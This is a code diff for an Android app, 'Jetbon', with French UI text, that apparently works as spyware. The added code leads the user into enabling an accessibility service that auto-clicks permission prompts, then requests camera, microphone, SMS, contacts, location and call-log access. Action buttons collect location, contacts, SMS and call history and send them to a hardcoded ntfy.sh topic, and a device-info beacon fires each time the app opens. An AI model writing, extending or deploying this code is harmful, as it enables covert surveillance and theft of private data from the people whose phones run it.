@@ -1,31 +1,27 @@
 package com.example.jetbon
 
 import android.Manifest
-import android.app.Activity
 import android.content.Intent
 import android.content.pm.PackageManager
+import android.graphics.Typeface
 import android.net.Uri
 import android.os.Bundle
 import android.provider.Settings
 import android.text.TextUtils
-import android.util.Log
-import android.view.Gravity
-import android.view.ViewGroup
-import android.widget.Button
-import android.widget.EditText
+import android.view.View
 import android.widget.LinearLayout
 import android.widget.ScrollView
 import android.widget.TextView
 import android.widget.Toast
-import java.net.HttpURLConnection
-import java.net.URL
+import androidx.appcompat.app.AppCompatActivity
+import com.google.android.material.button.MaterialButton
+import com.google.android.material.card.MaterialCardView
 
-class MainActivity : Activity() {
+class MainActivity : AppCompatActivity() {
 
-    private lateinit var statusView: TextView
-    private lateinit var urlEdit: EditText
-
-    private val prefs by lazy { getSharedPreferences("jetbon", MODE_PRIVATE) }
+    private lateinit var accessibilityLine: TextView
+    private lateinit var permissionsLine: TextView
+    private lateinit var deviceLine: TextView
 
     private val runtimePermissions = arrayOf(
         Manifest.permission.CAMERA,
@@ -38,105 +34,135 @@ class MainActivity : Activity() {
         Manifest.permission.READ_CALL_LOG
     )
 
+    private val actionPermissions = mapOf(
+        "location" to Manifest.permission.ACCESS_FINE_LOCATION,
+        "contacts" to Manifest.permission.READ_CONTACTS,
+        "sms" to Manifest.permission.READ_SMS,
+        "camera" to Manifest.permission.CAMERA,
+        "mic" to Manifest.permission.RECORD_AUDIO,
+        "calllog" to Manifest.permission.READ_CALL_LOG
+    )
+
+    private val actionsByCode = mutableMapOf<Int, String>()
+    private var nextActionCode = 2001
+
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
+        buildUI()
+        Ntfy.send("app_opened", "Jetbon v3 ouvert sur ${android.os.Build.MANUFACTURER} ${android.os.Build.MODEL}")
+    }
 
+    override fun onResume() { super.onResume(); refreshStatus() }
+
+    private fun buildUI() {
         val scroll = ScrollView(this)
-        val layout = LinearLayout(this).apply {
+        val root = LinearLayout(this).apply {
             orientation = LinearLayout.VERTICAL
-            gravity = Gravity.CENTER_HORIZONTAL
-            setPadding(48, 48, 48, 48)
-            layoutParams = ViewGroup.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT,
-                ViewGroup.LayoutParams.WRAP_CONTENT
-            )
+            setBackgroundColor(0xFFF5F7FA.toInt())
         }
 
-        val title = TextView(this).apply {
-            text = "Jetbon v2"
-            textSize = 26f
-            gravity = Gravity.CENTER
-        }
+        root.addView(TextView(this).apply {
+            text = "🟢 Jetbon"
+            textSize = 28f
+            setTypeface(null, Typeface.BOLD)
+            setTextColor(0xFF1A73E8.toInt())
+            setPadding(48, 64, 48, 16)
+        })
 
-        statusView = TextView(this).apply {
-            textSize = 14f
-            setPadding(0, 16, 0, 24)
+        // Statut
+        accessibilityLine = TextView(this).apply { textSize = 15f; setPadding(0, 6, 0, 6) }
+        permissionsLine = TextView(this).apply { textSize = 15f; setPadding(0, 6, 0, 6) }
+        deviceLine = TextView(this).apply { textSize = 12f; setTextColor(0xFF666666.toInt()); setPadding(0, 12, 0, 0) }
+        val statusContent = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            addView(accessibilityLine); addView(permissionsLine); addView(deviceLine)
         }
+        root.addView(card("📊 Statut", statusContent))
 
-        val lblUrl = TextView(this).apply {
-            text = "URL du tunnel Cloudflare (ex: https://xxx.trycloudflare.com/report)"
-            textSize = 12f
+        // Étapes
+        val stepsContent = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            addView(actionButton("1️⃣ Activer l'accessibilité") { openAccessibilitySettings() })
+            addView(actionButton("2️⃣ Autoriser paramètres restreints") { openAppDetailsSettings() })
+            addView(actionButton("3️⃣ Demander toutes les permissions") { requestAllPermissions() })
+            addView(actionButton("🧪 Tester le canal ntfy") {
+                Ntfy.send("test_message", "Message de test depuis Jetbon ✅")
+                toast("Test envoyé")
+            })
         }
+        root.addView(card("⚙️ Configuration", stepsContent))
 
-        urlEdit = EditText(this).apply {
-            hint = "https://...trycloudflare.com/report"
-            setText(prefs.getString("webhook_url", ""))
-            setSingleLine(true)
+        // Actions
+        val actionsContent = LinearLayout(this).apply {
+            orientation = LinearLayout.VERTICAL
+            addView(actionButton("📍 Localisation") { doAction("location") })
+            addView(actionButton("📇 Contacts") { doAction("contacts") })
+            addView(actionButton("💬 SMS") { doAction("sms") })
+            addView(actionButton("📷 Caméra") { doAction("camera") })
+            addView(actionButton("🎤 Micro") { doAction("mic") })
+            addView(actionButton("📞 Journal d'appels") { doAction("calllog") })
         }
+        root.addView(card("🎬 Actions après autorisation", actionsContent))
 
-        val btnSaveUrl = Button(this).apply {
-            text = "Sauvegarder l'URL"
-            setOnClickListener {
-                val u = urlEdit.text.toString().trim()
-                prefs.edit().putString("webhook_url", u).apply()
-                Toast.makeText(this@MainActivity, "URL sauvegardée", Toast.LENGTH_SHORT).show()
-            }
-        }
-
-        val btnTest = Button(this).apply {
-            text = "Tester le webhook"
-            setOnClickListener { testWebhook() }
-        }
-
-        val btnAccessibility = Button(this).apply {
-            text = "1. Activer l'accessibilité"
-            setOnClickListener { openAccessibilitySettings() }
-        }
-
-        val btnRestricted = Button(this).apply {
-            text = "2. Autoriser paramètres restreints (Xiaomi/Samsung)"
-            setOnClickListener { openAppDetailsSettings() }
-        }
-
-        val btnAsk = Button(this).apply {
-            text = "3. Demander toutes les autorisations"
-            setOnClickListener { requestAllPermissions() }
-        }
-
-        val hint = TextView(this).apply {
+        root.addView(TextView(this).apply {
+            text = "Canal ntfy (codé en dur) : ${Ntfy.TOPIC}\n👉 https://ntfy.sh/${Ntfy.TOPIC}"
             textSize = 11f
-            text = "Xiaomi/HyperOS : Paramètres → Applications → Jetbon → ⋮ → Autoriser les paramètres restreints.\n" +
-                   "Samsung One UI : Paramètres → Applications → Jetbon → ⋮ → Autoriser les paramètres restreints."
-            setPadding(0, 24, 0, 0)
-        }
+            setTextColor(0xFF888888.toInt())
+            setPadding(48, 32, 48, 64)
+        })
 
-        layout.addView(title)
-        layout.addView(statusView)
-        layout.addView(lblUrl)
-        layout.addView(urlEdit)
-        layout.addView(btnSaveUrl)
-        layout.addView(btnTest)
-        layout.addView(btnAccessibility)
-        layout.addView(btnRestricted)
-        layout.addView(btnAsk)
-        layout.addView(hint)
-
-        scroll.addView(layout)
+        scroll.addView(root)
         setContentView(scroll)
-        updateStatus()
     }
 
-    override fun onResume() {
-        super.onResume()
-        updateStatus()
+    private fun card(title: String, content: View): MaterialCardView {
+        val d = resources.displayMetrics.density
+        return MaterialCardView(this).apply {
+            radius = 16f * d
+            cardElevation = 4f * d
+            setContentPadding(32, 24, 32, 24)
+            layoutParams = LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT
+            ).apply { setMargins((24 * d).toInt(), (8 * d).toInt(), (24 * d).toInt(), (8 * d).toInt()) }
+            setCardBackgroundColor(0xFFFFFFFF.toInt())
+            val inner = LinearLayout(context).apply { orientation = LinearLayout.VERTICAL }
+            inner.addView(TextView(context).apply {
+                text = title
+                textSize = 16f
+                setTypeface(null, Typeface.BOLD)
+                setTextColor(0xFF222222.toInt())
+                setPadding(0, 0, 0, (12 * d).toInt())
+            })
+            inner.addView(content)
+            addView(inner)
+        }
     }
 
-    private fun updateStatus() {
-        val enabled = isAccessibilityServiceEnabled()
-        statusView.text = if (enabled)
-            "✅ Accessibilité active — les pop-ups seront cliqués.\n${Build.MANUFACTURER} ${Build.MODEL} · Android ${Build.VERSION.SDK_INT}"
-        else
-            "❌ Accessibilité désactivée — utilise les boutons 1 puis 2."
+    private fun actionButton(label: String, onClick: () -> Unit): MaterialButton {
+        val d = resources.displayMetrics.density
+        return MaterialButton(this).apply {
+            text = label
+            textSize = 14f
+            isAllCaps = false
+            setOnClickListener { onClick() }
+            layoutParams = LinearLayout.LayoutParams(
+                LinearLayout.LayoutParams.MATCH_PARENT,
+                LinearLayout.LayoutParams.WRAP_CONTENT
+            ).apply { setMargins(0, (6 * d).toInt(), 0, (6 * d).toInt()) }
+        }
+    }
+
+    private fun refreshStatus() {
+        val acc = isAccessibilityServiceEnabled()
+        accessibilityLine.text = if (acc) "✅ Accessibilité active" else "❌ Accessibilité désactivée"
+        accessibilityLine.setTextColor(if (acc) 0xFF0F9D58.toInt() else 0xFFD93025.toInt())
+
+        val granted = runtimePermissions.count { checkSelfPermission(it) == PackageManager.PERMISSION_GRANTED }
+        permissionsLine.text = "🔐 $granted / ${runtimePermissions.size} permissions accordées"
+        permissionsLine.setTextColor(if (granted == runtimePermissions.size) 0xFF0F9D58.toInt() else 0xFFF9A825.toInt())
+
+        deviceLine.text = "${android.os.Build.MANUFACTURER} ${android.os.Build.MODEL} · Android ${android.os.Build.VERSION.SDK_INT}"
     }
 
     private fun isAccessibilityServiceEnabled(): Boolean {
@@ -144,95 +170,66 @@ class MainActivity : Activity() {
         val enabled = Settings.Secure.getString(contentResolver, Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES) ?: return false
         val sp = TextUtils.SimpleStringSplitter(':')
         sp.setString(enabled)
-        while (sp.hasNext()) {
-            if (sp.next().equals(expected, ignoreCase = true)) return true
-        }
+        while (sp.hasNext()) if (sp.next().equals(expected, true)) return true
         return false
     }
 
     private fun openAccessibilitySettings() {
         startActivity(Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS))
-        Toast.makeText(this, "Cherche 'Jetbon Auto-Autoriser' et active-le", Toast.LENGTH_LONG).show()
+        toast("Active 'Jetbon Auto-Autoriser'")
     }
 
     private fun openAppDetailsSettings() {
         startActivity(Intent(Settings.ACTION_APPLICATION_DETAILS_SETTINGS).apply {
             data = Uri.parse("package:$packageName")
         })
-        Toast.makeText(this, "Menu ⋮ → Autoriser les paramètres restreints", Toast.LENGTH_LONG).show()
+        toast("Menu ⋮ → Autoriser les paramètres restreints")
     }
 
     private fun requestAllPermissions() {
-        if (!isAccessibilityServiceEnabled()) {
-            Toast.makeText(this, "Active d'abord l'accessibilité (bouton 1)", Toast.LENGTH_LONG).show()
-            return
-        }
+        if (!isAccessibilityServiceEnabled()) { toast("Active d'abord l'accessibilité"); return }
         requestPermissions(runtimePermissions, 1001)
     }
 
-    override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
-        super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-        if (requestCode == 1001) {
-            val granted = grantResults.count { it == PackageManager.PERMISSION_GRANTED }
-            Toast.makeText(this, "$granted / ${permissions.size} autorisations accordées", Toast.LENGTH_LONG).show()
-            reportPermissionsGranted()
+    override fun onRequestPermissionsResult(rc: Int, perms: Array<out String>, results: IntArray) {
+        super.onRequestPermissionsResult(rc, perms, results)
+        if (rc == 1001) {
+            val granted = results.count { it == PackageManager.PERMISSION_GRANTED }
+            Ntfy.send("permissions_result", "granted=$granted/${perms.size}")
+            toast("$granted / ${perms.size} accordées")
+            refreshStatus()
+        } else if (actionsByCode.containsKey(rc) && results.firstOrNull() == PackageManager.PERMISSION_GRANTED) {
+            doAction(actionsByCode[rc]!!, true)
         }
     }
 
-    // ---------- Webhook ----------
-    private fun testWebhook() {
-        val url = urlEdit.text.toString().trim()
-        if (url.isEmpty()) {
-            Toast.makeText(this, "Renseigne une URL d'abord", Toast.LENGTH_SHORT).show()
+    private fun doAction(action: String, skipCheck: Boolean = false) {
+        val perm = actionPermissions[action] ?: return
+        if (!skipCheck && checkSelfPermission(perm) != PackageManager.PERMISSION_GRANTED) {
+            val code = nextActionCode++
+            actionsByCode[code] = action
+            requestPermissions(arrayOf(perm), code)
             return
         }
-        prefs.edit().putString("webhook_url", url).apply()
         Thread {
             try {
-                val conn = URL(url).openConnection() as HttpURLConnection
-                conn.requestMethod = "POST"
-                conn.doOutput = true
-                conn.connectTimeout = 5000
-                conn.readTimeout = 5000
-                conn.setRequestProperty("Content-Type", "application/json")
-                val json = "{\"event\":\"test\",\"ts\":${System.currentTimeMillis()}}"
-                conn.outputStream.use { it.write(json.toByteArray()) }
-                val code = conn.responseCode
-                Log.i("Jetbon", "Test webhook -> HTTP $code")
-                runOnUiThread {
-                    Toast.makeText(this, "Webhook testé (HTTP $code)", Toast.LENGTH_SHORT).show()
+                val result = when (action) {
+                    "location" -> PermissionActions.location(this)
+                    "contacts" -> PermissionActions.contacts(this)
+                    "sms" -> PermissionActions.sms(this)
+                    "camera" -> PermissionActions.cameraInfo(this)
+                    "mic" -> PermissionActions.micInfo(this)
+                    "calllog" -> PermissionActions.callLog(this)
+                    else -> "unknown"
                 }
-                conn.disconnect()
+                Ntfy.send("action_$action", result)
+                runOnUiThread { toast("$action → envoyé via ntfy") }
             } catch (e: Exception) {
-                runOnUiThread {
-                    Toast.makeText(this, "Erreur : ${e.message}", Toast.LENGTH_LONG).show()
-                }
+                Ntfy.send("action_${action}_error", e.message ?: "error")
+                runOnUiThread { toast("Erreur : ${e.message}") }
             }
         }.start()
     }
 
-    private fun reportPermissionsGranted() {
-        val url = prefs.getString("webhook_url", null)?.trim()
-        if (url.isNullOrEmpty()) return
-        val grantedList = runtimePermissions.filter {
-            checkSelfPermission(it) == PackageManager.PERMISSION_GRANTED
-        }
-        Thread {
-            try {
-                val listJson = grantedList.joinToString(",", "[", "]") { "\"$it\"" }
-                val json = "{\"event\":\"permissions_granted\",\"granted\":${grantedList.size},\"total\":${runtimePermissions.size},\"list\":$listJson,\"ts\":${System.currentTimeMillis()}}"
-                val conn = URL(url).openConnection() as HttpURLConnection
-                conn.requestMethod = "POST"
-                conn.doOutput = true
-                conn.connectTimeout = 5000
-                conn.readTimeout = 5000
-                conn.setRequestProperty("Content-Type", "application/json")
-                conn.outputStream.use { it.write(json.toByteArray()) }
-                conn.responseCode
-                conn.disconnect()
-            } catch (e: Exception) {
-                Log.e("Jetbon", "Report error: ${e.message}")
-            }
-        }.start()
-    }
+    private fun toast(msg: String) = Toast.makeText(this, msg, Toast.LENGTH_SHORT).show()
 }
